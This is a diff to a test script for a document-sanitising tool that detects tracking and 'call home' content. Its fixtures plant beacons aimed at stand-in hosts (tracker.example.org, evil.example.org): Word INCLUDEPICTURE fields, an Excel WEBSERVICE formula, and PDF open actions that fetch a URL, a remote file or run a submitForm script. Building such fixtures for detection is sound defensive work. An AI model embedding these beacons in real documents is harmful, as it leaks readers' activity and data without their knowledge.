@@ -5,7 +5,9 @@ Needs the sandbox's tools (exiftool, poppler, LibreOffice), so run it in the san
 """
 import io
 import re
+import struct
 import sys
+import time
 import tempfile
 import zipfile
 from email.message import EmailMessage
@@ -16,7 +18,7 @@ import docx  # noqa: E402
 import openpyxl  # noqa: E402
 import pymupdf  # noqa: E402
 from PIL import Image  # noqa: E402
-from unburnt import clean, inspect_file  # noqa: E402
+from unburnt import clean, inspect_file, old_office  # noqa: E402
 
 fails = 0
 T = "http://tracker.example.org/x.png"
@@ -43,7 +45,13 @@ def word(*paras, tracked=False):
         d.add_paragraph(p)
     d.save(f)
     rel = f'<Relationship Id="rId99" Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/image" Target="{T}" TargetMode="External"/></Relationships>'
-    return rewrite(f.getvalue(), lambda n, x: x.replace("</Relationships>", rel) if n == "word/_rels/document.xml.rels" else x) if tracked else f.getvalue()
+    pic = ('<w:p><w:r><w:drawing><wp:inline xmlns:wp="http://schemas.openxmlformats.org/drawingml/2006/wordprocessingDrawing"><wp:extent cx="95250" cy="95250"/>'
+           '<wp:docPr id="9" name="p"/><a:graphic xmlns:a="http://schemas.openxmlformats.org/drawingml/2006/main"><a:graphicData uri="http://schemas.openxmlformats.org/drawingml/2006/picture">'
+           '<pic:pic xmlns:pic="http://schemas.openxmlformats.org/drawingml/2006/picture"><pic:nvPicPr><pic:cNvPr id="9" name="p"/><pic:cNvPicPr/></pic:nvPicPr><pic:blipFill>'
+           '<a:blip xmlns:r="http://schemas.openxmlformats.org/officeDocument/2006/relationships" r:link="rId99"/><a:stretch><a:fillRect/></a:stretch></pic:blipFill><pic:spPr><a:xfrm><a:off x="0" y="0"/>'
+           '<a:ext cx="95250" cy="95250"/></a:xfrm><a:prstGeom prst="rect"><a:avLst/></a:prstGeom></pic:spPr></pic:pic></a:graphicData></a:graphic></wp:inline></w:drawing></w:r></w:p><w:sectPr')
+    change = {"word/_rels/document.xml.rels": lambda x: x.replace("</Relationships>", rel), "word/document.xml": lambda x: x.replace("<w:sectPr", pic, 1)}
+    return rewrite(f.getvalue(), lambda n, x: change.get(n, str)(x)) if tracked else f.getvalue()
 
 
 def sheet(rows, inline):
@@ -171,10 +179,86 @@ with tempfile.TemporaryDirectory() as td:
     with pymupdf.open(res["output"]) as d:
         check("a phone photo is the right way up in the copy", d[0].rect.height > d[0].rect.width, d[0].rect)
 
+    def code(*runs):
+        """A Word file with a field, its code split over runs the way Word splits it."""
+        f = '<w:p><w:r><w:fldChar w:fldCharType="begin"/></w:r>' + "".join(f"<w:r><w:instrText>{c}</w:instrText></w:r>" for c in runs) + '<w:r><w:fldChar w:fldCharType="end"/></w:r></w:p><w:sectPr'
+        return rewrite(word("Please link the import figures to the DDE report, and include the picture."), lambda n, x: x.replace("<w:sectPr", f, 1) if n == "word/document.xml" else x)
+    r = look("plain.docx", code('HYPERLINK "https://www.canada.ca/link/import"'))
+    check("ordinary words that are also field names are not a tracker", not has(r, "call_home", ""), r)
+    r = look("field.docx", code(" INCLUDE", f'PICTURE "{T}" \\d'))
+    check("a field that fetches is found, even split over runs", has(r, "call_home", "INCLUDEPICTURE"), r)
+    r = look("cell.xlsx", sheet([["Total", '=WEBSERVICE("http://tracker.example.org/x")'], ["Sum", "=SUM(A1:A9)"]], True))
+    check("a formula that fetches is found, a sum is not", sum(f.kind == "call_home" for f in r.findings) == 1, r)
+
+    def acts(action, more=""):
+        """A PDF that does something when it opens. {n} in the action is the number of an object holding `more`."""
+        d = pymupdf.open(stream=pdf(), filetype="pdf")
+        n = d.get_new_xref()
+        d.update_object(n, "<<>>")
+        d.update_stream(n, more.encode())
+        d.xref_set_key(d.pdf_catalog(), "OpenAction", action.replace("{n}", f"{n} 0 R").replace("{page}", f"{d[0].xref} 0 R"))
+        return d.tobytes(deflate=True)
+    for what, action, more, bad in (
+            ("opens at page 1", "[{page} /XYZ null null 1]", "", False), ("opens at page 1, as an action", "<</S/GoTo/D[{page} /Fit]>>", "", False),
+            ("opens a URL", f"<</S/URI/URI({T})>>", "", True), ("opens a file on a server", r"<</S/GoToR/F(\\\\evil.example.org\\x\\y.pdf)/D[0/Fit]>>", "", True),
+            ("runs a script that sends the form", "<</S/JavaScript/JS {n}>>", f'this.submitForm("{T}")', True)):
+        r = look("acts.pdf", acts(action, more))
+        check(f"a PDF that {what} is {'a tracker' if bad else 'ordinary'}", has(r, "call_home", "when the PDF opens") == bad and (bad or not r.findings or all(f.severity == "low" for f in r.findings)), r.findings)
+
+    def table(*rows):
+        """Word's list of who saved a document and where, as it sits in a .doc."""
+        put = lambda s: struct.pack("<H", len(s)) + s.encode("utf-16-le")  # noqa: E731
+        return b"\xff\xff" + struct.pack("<HH", 2 * len(rows), 0) + b"".join(put(a) + put(b) for a, b in rows)
+    (td / "plain.docx").write_bytes(word("Nothing to see."))
+    clean.soffice(td / "plain.docx", td, "doc")
+    saved = (td / "plain.doc").read_bytes()
+    r = look("saved.doc", saved + b"\x00" * 64 + table(("Dana Whitfield", r"C:\Documents and Settings\dwhitfield\Desktop\memo.doc"), ("T. Okafor", r"\\FILESRV2\legal\memo final.doc")) + b"\x00" * 64)
+    check("who saved an old Word file, and where, is found", has(r, "identifies_source", "Dana Whitfield: C:") and has(r, "identifies_source", "T. Okafor: "), r.findings)
+    check("a server in that list is not a tracker", not any(f.kind == "call_home" for f in r.findings), r.findings)
+    book = b"\x5c\x00\x70\x00" + struct.pack("<HB", 14, 0) + b"Dana Whitfield".ljust(109)
+    check("the last person to open an old workbook is found", old_office.last_user(b"\x09\x08" + book + b"\x00" * 9) == ["Dana Whitfield"])
+    mode = "HP LaserJet 4 Room 12".encode("utf-16-le").ljust(64, b"\x00") + b"\x01\x04\x00\x05\xdc\x00"
+    check("the printer in old print settings is found", old_office.printers(b"xx" + mode + b"\x00" * 40) == ["HP LaserJet 4 Room 12"])
+
+    (td / "memo.docx").write_bytes(word("Only the four ward managers got this list.", tracked=True))
+    (td / "pay.xlsx").write_bytes(sheet([["Name", "Paid"], ["Tom Okafor", 84.1]], True))
+    for src, end in (("memo.docx", "doc"), ("memo.docx", "rtf"), ("memo.docx", "odt"), ("pay.xlsx", "xls"), ("pay.xlsx", "ods")):
+        clean.soffice(td / src, td, end)
+        if end == "rtf":  # LibreOffice packs the picture into an .rtf; Word leaves the link
+            p, field = td / "memo.rtf", '{\\field{\\*\\fldinst {\\rtlch  INCLUDE}{PICTURE "%s" \\\\d }}{\\fldrslt }}' % T
+            p.write_text(p.read_text("latin-1").rstrip()[:-1] + field + "}", "latin-1")
+        r = inspect_file.inspect(td / f"{Path(src).stem}.{end}")
+        want = "ward managers" if src == "memo.docx" else "Tom Okafor, 84.1"
+        check(f".{end}: read as words, not as bytes", want in words(r) and "\ufffd" not in words(r) and not r.errors, (r.errors, words(r)[:300]))
+        if src == "memo.docx":
+            check(f".{end}: its tracker is found", any(f.kind == "call_home" and "tracker.example.org" in f.excerpt for f in r.findings), r.findings)
+        copy(f"{Path(src).stem}.{end}")
+    if ".heic" in Image.registered_extensions():
+        Image.new("RGB", (640, 480), "white").save(td / "photo.heic")
+        copy("photo.heic")
+    else:
+        print("--   no pillow-heif here, so iPhone photos were not tested")
+
     evil = mail("Link", "", html=f'<p>Read <a href="https://evil.example.org/a">this</a><img src="{T}"></p><style>x</style>')
     r = look("web.eml", evil)
     check("an email's web part is still inspected", has(r, "call_home", T), r)
     copy("web.eml")
+
+    # A damaged part: its own words are lost and that is said, the others are still read.
+    whole = word("Only the four ward managers got this list.", tracked=True)
+    at = whole.index(b"word/document.xml") + len("word/document.xml") + 40
+    hurt = bytearray(whole)
+    hurt[at] ^= 0xFF
+    r = look("hurt.docx", bytes(hurt))
+    check("a damaged part is reported and the rest still read", r.errors == ["damaged, could not be read: word/document.xml"] and has(r, "call_home", T), (r.errors, r.findings))
+    began = time.time()
+    (td / "clip.swf").write_bytes(b"CWS\x07" + b"\x40\x01\x00\x00" + b"\x78\x9c" + b"\x11" * 300)
+    try:
+        clean.pixels(td / "clip.swf", td / "clean")
+        said = "a copy was made"
+    except RuntimeError as e:
+        said = str(e)
+    check("a file that has no pages is refused at once", "not something that can be shown as pages" in said and time.time() - began < 5, said)
 
 print("failures:", fails)
 sys.exit(1 if fails else 0)
